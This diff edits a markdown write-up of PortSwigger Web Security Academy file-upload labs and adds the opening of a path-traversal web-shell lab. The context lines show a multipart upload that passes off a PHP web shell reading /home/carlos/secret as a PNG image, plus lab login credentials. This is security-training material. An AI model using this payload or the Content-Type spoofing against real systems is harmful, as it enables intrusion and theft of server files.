@@ -39,7 +39,7 @@
         ```
         -----------------------------110021003736074269862781810296
         Content-Disposition: form-data; name="avatar"; filename="exploit.php"
-        Content-Type: image/png
+       *Content-Type: image/png*
 
         <?php echo file_get_contents('/home/carlos/secret'); ?>
         -----------------------------110021003736074269862781810296
@@ -54,6 +54,19 @@
         ```
     8. Visit `/files/avatars/exploit.php`.
 
+</details>
 
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/file-upload/lab-file-upload-web-shell-upload-via-path-traversal):<br>Web shell upload via path traversal
+
+</summary>
+
+***This lab contains a vulnerable image upload function. The server is configured to prevent execution of user-supplied files, but this restriction can be bypassed by exploiting a [secondary vulnerability](https://portswigger.net/web-security/file-path-traversal).<br>To solve the lab, upload a basic PHP web shell and use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner.<br>You can log in to your own account using the following credentials: `wiener:peter`***
+
+- Solution
+
+    1. Log in as `wiener:peter`.
 
 </details>
